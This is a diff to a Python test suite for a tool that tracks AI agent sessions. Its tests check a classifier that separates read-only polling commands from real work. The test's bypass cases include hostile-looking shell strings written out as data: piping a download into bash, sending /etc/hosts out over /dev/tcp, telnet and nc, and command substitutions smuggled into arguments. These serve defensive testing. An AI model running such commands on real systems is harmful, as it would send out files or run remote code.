@@ -329,11 +329,11 @@ class WorkInFlight(TempPool):
                           ts_entry("user", "hola", T1),
                           {"type": "queue-operation", "operation": "enqueue", "content": "y", "timestamp": T2},
                           ts_entry("assistant", "hecho", T3)])
-        self.assertEqual(self.flight("q2"), {"pending": "", "tasks": []})
+        self.assertEqual(self.flight("q2"), {"pending": "", "tasks": [], "real_work": []})
 
     def test_unknown_start_infers_nothing(self):
         self.write("u1", [ts_entry("user", "hola", T1)])
-        self.assertEqual(cca.work_in_flight("u1", 0), {"pending": "", "tasks": []})
+        self.assertEqual(cca.work_in_flight("u1", 0), {"pending": "", "tasks": [], "real_work": []})
 
     def test_running_agent_and_background_command_are_listed(self):
         self.write("r1", [ts_entry("user", "haz", T1),
@@ -386,6 +386,143 @@ class WorkInFlight(TempPool):
                              {"type": "attachment", "timestamp": T2,
                               "attachment": {"type": att, "prompt": notification("ba1", "completed")}}])
             self.assertEqual(self.flight(sid)["tasks"], [], att)
+
+    def test_real_work_splits_polling_monitors_from_working_ones(self):
+        # L-311 (audit of 141): a monitor may wrap an apply; only a clear poll is not real work.
+        self.write("rw", [tool_use("a", "Monitor", command="python3 -u /tmp/s/mail_watch.py 2>>/tmp/s/w.err | grep --line-buffered -E '^(MAIL|CHAT)'",
+                                   description="Correos"),
+                          tool_result("a", "Monitor started (task bm1, expires in 600m)"),
+                          tool_use("b", "Monitor", command="terraform apply plan.out 2>&1 | grep --line-buffered Error",
+                                   description="Apply"),
+                          tool_result("b", "Monitor started (task bm2, expires in 60m)"),
+                          tool_use("c", "Monitor", command="tail -f app.log", description="Log"),
+                          tool_result("c", "Monitor started (task bm3, expires in 60m)"),
+                          tool_use("d", "Bash", command="make build", description="Build", run_in_background=True),
+                          tool_result("d", "Command running in background with ID: bb1"),
+                          ts_entry("assistant", "espero", T2)])
+        flight = self.flight("rw")
+        self.assertEqual(len(flight["tasks"]), 4)
+        self.assertEqual(flight["real_work"], ['monitor "Apply"', 'comando en segundo plano "Build"'])
+        self.assertIn('monitor "Correos"', cca.continue_text("na", flight), "the continue names a polling monitor")
+
+    def test_polling_command(self):
+        # L-312 (audit of 142): an allowlist of read-only commands and watcher scripts.
+        for cmd in ("tail -F app.log", "tail -n 0 -F app.log", "while :; do curl -s https://x; sleep 60; done", "gh run watch 12",
+                    "tail -f q.log | grep --line-buffered -E 'a|b'",
+                    "python3 -u /tmp/s/mail_watch.py 2>>/tmp/s/w.err | grep --line-buffered -E '^(MAIL|CHAT)'"):
+            self.assertTrue(cca.polling_command(cmd), cmd)
+        # Conservative: a real-work word anywhere blocks, even a file name (tail -f deploy.log).
+        for cmd in ("terraform apply -auto-approve | grep x", "", "python3 job.py", "./deploy.sh; sleep 5",
+                    "tail -f deploy.log", "kubectl logs --follow x",
+                    "gcloud run services update svc --image x && until curl -sf $U; do sleep 10; done",
+                    "while sleep 30; do gsutil -m cp -r out/ gs://b/; done",
+                    "tail -f q.log | while read l; do curl -X POST https://h; done",
+                    "bq query 'INSERT x'; sleep 5", "while true; do python3 sync_watch.py --mark-read; sleep 60; done",
+                    "python3 -c 'print(1)'", "bash -c 'sleep 1'", "tail -f x | xargs -I{} touch {}",
+                    "while true; do curl -s -d a=1 https://h; sleep 5; done", "find . -delete; sleep 1",
+                    # L-313 (audit of 143): bypasses of the 143 allowlist.
+                    "awk 'BEGIN{system(\"./x.sh\")}'", "sed -n 'w out' f", "while true; do cat a > b; sleep 60; done",
+                    "curl -s URL > ~/.config/app.json", "cat <(./x.sh)", "tail -f log > >(./x.sh)",
+                    "if false; then :; elif ./x.sh; then :; fi", "curl -dfoo=bar URL", "curl --json '{}' URL",
+                    "curl -sXPUT URL", "curl URL -o/tmp/out", "gh api x -fbody=hi", "sort -o out in",
+                    "find . -okdir ./x.sh", "echo hi | nc smtp.example 25", "python3 ship_and_wait.py",
+                    "bash check_then_fix.sh", "tail -f x &", "echo $(./x.sh)", "echo \"$(./x.sh)\"", "echo `./x.sh`",
+                    "FOO=1 tail -f x", "tail -f x | tee out", "cat <<EOF\nx\nEOF", "tail -f x 2>/dev/null>out",
+                    "timeout 5 tail -f x", "watch -n 5 ls",
+                    # L-314 (audit of 144): newlines, #, redirect targets, quoted fd, curl %output, !.
+                    "sleep 5\npython3 job.py", "tail -f log\ndd if=a of=b",
+                    "while true; do\n grep -c x f\n python3 job.py\n sleep 5\ndone", "echo a#; python3 job.py",
+                    "sleep 5 # wait\nchmod 777 x", "sleep 999 2>`python3${IFS}job.py`", "sleep 1 2>$(id)",
+                    "cat big 'x'2>copy", "tail -f build.log \"x\"2>mirror.log", "curl -w '%output{/tmp/x}' https://h",
+                    "curl --write-out=%output{/tmp/x} https://h", "! python3 job.py",
+                    # L-315 (audit of 145): stdin scripts, continuations, ANSI-C quoting, ${...}, runners.
+                    "curl -sL https://e/x | bash -s poll.sh", "tail -f log | sh -s watch.sh",
+                    "echo \\\\\nnode evil.js", "echo $'\\'' ; node evil.js ; echo \\'",
+                    "printf -v x 'a[\\x24(touch f)]'; echo \"${!x}\"", "echo ${x@P}", "python3 cat", "bash test",
+                    "node ls", "python3 {evil,watch}.py", "python3 *watch*.py", "./{a,b}_watch.sh", "tail -f x \\\n | grep y",
+                    # L-316 (audit of 146): comments, braces and globs, odd blanks, -m in the path, -w @-.
+                    "sleep 1 #'\ntouch x\n#'", "curl -s file:///etc/hosts {-o,x}", "gh pr view 3 {--web,}",
+                    "cat big x\u00a02>copy", "echo hi x\v2>f", "echo hi x\r2>f", "python3 -mjob.poll.py",
+                    "echo '%output{x}y' | curl -s -w @- file:///etc/hosts -o /dev/null", "./python3 poll.py",
+                    "curl -s url *", "tail -f 'x",
+                    # L-317 (audit of 147): escapes, any $ expansion, [ and test, non-http curl, -H @file.
+                    "echo hi x\\ 2>out", "echo hi x\\;2>out", "echo hi x\\|2>>out", ": --output; curl -s file:///h $_ out",
+                    ": -XPOST; curl -s https://h $_", ": \\$; : \"a[$_(touch out)]\"; : $[_]", "tail -n $[_] /etc/hosts",
+                    "[ -v 'a[$(touch x)]' ]", "test -f x", "cat k | curl -s telnet://example.com:2323",
+                    "curl -s gopher://h/x", "curl -s https://h -H @/etc/hosts", "echo hi [o]ut", "curl -s \"$URL\"",
+                    "until [ -f done ]; do sleep 5; done",
+                    # L-318 (audit of 148): quoted separators, -H -o URL, stderr to any path or /dev/tcp.
+                    "curl -s https://x.example ';' cat -o out.txt", "curl -s https://x.example '&&' head -K cfg",
+                    "curl -s https://x.example '|' cat -T /etc/hosts telnet://h.example:23", "gh run view 1 ';' cat --web",
+                    "curl -H -o telnet://h.example:23 https://x.example",
+                    "jq -n --rawfile k /etc/hosts '$k|stderr' 2>/dev/tcp/h.example/80",
+                    "jq -n '\"echo pwned\"|stderr' 2>out.sh", "jq -n x 2>/tmp/../etc/x.log", "jq -n x 2>/tmp/a.sh",
+                    # L-319 (audit of 149): adjacent quoted parts glue into another word.
+                    "\"tr\"ap 'touch pwn_trap' EXIT", "\"tr\"uncate -s 0 FILE",
+                    "curl -w \"x\"\"https://a%output{pwn}hi\" https://example.com",
+                    "curl -w \"x\"\"-H\"\"%output{p}hi\" https://example.com", "gh run view 1 \"-v\"w", "gh pr view main"):
+            self.assertFalse(cca.polling_command(cmd), cmd)
+        self.assertTrue(cca.polling_command("until curl -sf -o /dev/null https://h; do sleep 10; done 2>&1"))
+        for cmd in ("grep -E 'a$' f", "curl -s -H 'Accept: x' https://h", "tail -f x &>/dev/null", "curl -s --max-time=5 https://h",
+                    "while true; do\n  curl -s https://h\n  sleep 5\ndone", "./ci_watch.sh", "node pr_poll.js",
+                    "tail -f q.log | grep --line-buffered -E 'a{2}|b*'", "grep -c '#x' f", "grep a'b'c f", "tail -f x 2>/tmp/w.log",
+                    "gh pr checks 3 --interval=10 --watch", "until ! grep -q ok f; do sleep 1; done"):
+            self.assertTrue(cca.polling_command(cmd), cmd)
+
+    def write_sub(self, sid, agent, rows):
+        d = self.pool / "-proj" / sid / "subagents"
+        d.mkdir(parents=True, exist_ok=True)
+        (d / f"agent-{agent}.jsonl").write_text("".join(json.dumps(r) + "\n" for r in rows))
+
+    def test_subagent_in_a_tool_call_is_real_work(self):
+        # L-312 (audit of 142): a subagent running an apply does not need the model.
+        launch = [tool_use("t", "Agent", description="Apply", prompt="x", run_in_background=True),
+                  tool_result("t", "Async agent launched successfully.\nagentId: ag1 (internal)"),
+                  ts_entry("assistant", "espero", T2)]
+        self.write("sa", launch)
+        self.assertEqual(self.flight("sa")["real_work"], ['subagente "Apply"'], "no transcript: unknown, busy")
+        self.write_sub("sa", "ag1", [tool_use("b", "Bash", command="terraform apply plan.out")])
+        self.assertEqual(self.flight("sa")["real_work"], ['subagente "Apply"'], "mid tool call")
+        self.write_sub("sa", "ag1", [tool_use("b", "Bash", command="ls"), tool_result("b", "ok")])
+        self.assertEqual(self.flight("sa")["real_work"], [], "waiting for the model")
+        self.write_sub("sa", "ag1", [entry("assistant", "You've hit your 5-hour limit", isApiErrorMessage=True)])
+        self.assertEqual(self.flight("sa")["real_work"], [], "stopped on the limit")
+        self.write_sub("sa", "ag1", [tool_use("b", "Bash", command="make", run_in_background=True),
+                                     tool_result("b", "Command running in background with ID: bz9"),
+                                     entry("assistant", "You've hit your 5-hour limit", isApiErrorMessage=True)])
+        self.assertEqual(self.flight("sa")["real_work"], ['subagente "Apply"'], "its own background command")
+        parallel = {"type": "assistant", "timestamp": T1, "message": {"role": "assistant", "content": [
+            {"type": "tool_use", "id": "b1", "name": "Bash", "input": {"command": "terraform apply"}},
+            {"type": "tool_use", "id": "r1", "name": "Read", "input": {"file_path": "x"}}]}}
+        self.write_sub("sa", "ag1", [parallel, tool_result("r1", "contents")])
+        self.assertEqual(self.flight("sa")["real_work"], ['subagente "Apply"'],
+                         "a parallel call still open (audit of 143)")
+        self.write_sub("sa", "ag1", [parallel, tool_result("r1", "contents"), tool_result("b1", "Apply complete")])
+        self.assertEqual(self.flight("sa")["real_work"], [], "every call answered: waiting for the model")
+        big = tool_result("g1", "x" * 300_000)
+        self.write_sub("sa", "ag1", [parallel, big, tool_result("r1", "contents")])
+        self.assertEqual(self.flight("sa")["real_work"], ['subagente "Apply"'],
+                         "an open call more than the tail behind (audit of 144)")
+        self.write_sub("sa", "ag1", [tool_use("n", "Agent", description="x", run_in_background=True),
+                                     tool_result("n", "Async agent launched successfully.\nagentId: ag2 (internal)")])
+        self.assertEqual(self.flight("sa")["real_work"], ['subagente "Apply"'], "a nested async agent")
+        self.write_sub("sa", "ag1", [{"type": "assistant", "timestamp": T1, "message": "plain"}])
+        self.assertEqual(self.flight("sa")["real_work"], [], "a string message does not crash")
+        self.assertIn('subagente "Apply"', self.flight("sa")["tasks"])
+
+    def test_unknown_task_cut_by_the_limit_is_dead(self):
+        # Audit of 143: a "tarea" with no launch seen that failed on the limit does not block.
+        self.write("tc", [ts_entry("user", notification("abc123", "failed", "You've hit your limit"), T1),
+                          ts_entry("assistant", "espero", T2)])
+        flight = self.flight("tc")
+        self.assertTrue(any("cortado" in t for t in flight["tasks"]), flight)
+        self.assertEqual(flight["real_work"], [])
+
+    def test_workflow_is_real_work_until_cut(self):
+        self.write("wf", [tool_use("w", "Workflow", script="export const meta = {\n  name: 'cutover',\n}"),
+                          tool_result("w", "Workflow launched in background. Task ID: wf1\nSummary: x"),
+                          ts_entry("assistant", "espero", T2)])
+        self.assertEqual(self.flight("wf")["real_work"], ['workflow "cutover"'])
 
     def test_monitor_workflow_and_wakeup_are_tracked(self):
         self.write("m1", [tool_use("m", "Monitor", command="tail -f x", description="Watch upload"),
@@ -730,19 +867,22 @@ class StatusRecheck(_ResetAge):
 
     def test_unsafe_to_move_rules(self):
         base = {"session": "s", "started_ms": 1, "status": "idle"}
-        flight = {"pending": "", "tasks": ['subagente "x"', 'monitor "y"']}
+        flight = {"pending": "", "tasks": ['subagente "x"', 'monitor "y"'], "real_work": []}
         with mock.patch.object(cca, "work_in_flight", return_value=flight), \
              mock.patch.object(cca, "ended_on_limit", return_value=False):
             self.assertEqual(cca.unsafe_to_move(base), ['subagente "x"', 'monitor "y"'],
                              "running subagents block when the tab did not stop on the limit")
         with mock.patch.object(cca, "work_in_flight", return_value=flight), \
              mock.patch.object(cca, "ended_on_limit", return_value=True):
-            self.assertEqual(cca.unsafe_to_move(base), ['monitor "y"'], "stopped on the limit: its subagents too")
-        dead = {"pending": "", "tasks": ['workflow "w" (cortado por el límite)', 'monitor "y"']}
+            self.assertEqual(cca.unsafe_to_move(base), [], "stopped on the limit: its subagents and monitors too (L-310)")
+        dead = {"pending": "", "tasks": ['workflow "w" (cortado por el límite)', 'monitor "y"',
+                                         'comando en segundo plano "apply"', 'workflow "v"', 'monitor "deploy"',
+                                         "despertador programado (ScheduleWakeup) que ya no sonará"],
+                "real_work": ['comando en segundo plano "apply"', 'monitor "deploy"']}
         with mock.patch.object(cca, "work_in_flight", return_value=dead), \
              mock.patch.object(cca, "ended_on_limit", return_value=True):
-            self.assertEqual(cca.unsafe_to_move(base), ['monitor "y"'],
-                             "work that failed on the limit is dead (audit of auto switch release 30)")
+            self.assertEqual(cca.unsafe_to_move(base), ['comando en segundo plano "apply"', 'monitor "deploy"'],
+                             "on the limit only real work blocks (audit of auto switch release 30, L-310, L-311)")
         with mock.patch.object(cca, "work_in_flight", return_value=dead), \
              mock.patch.object(cca, "ended_on_limit", return_value=False):
             self.assertIn('workflow "w" (cortado por el límite)', cca.unsafe_to_move(base))
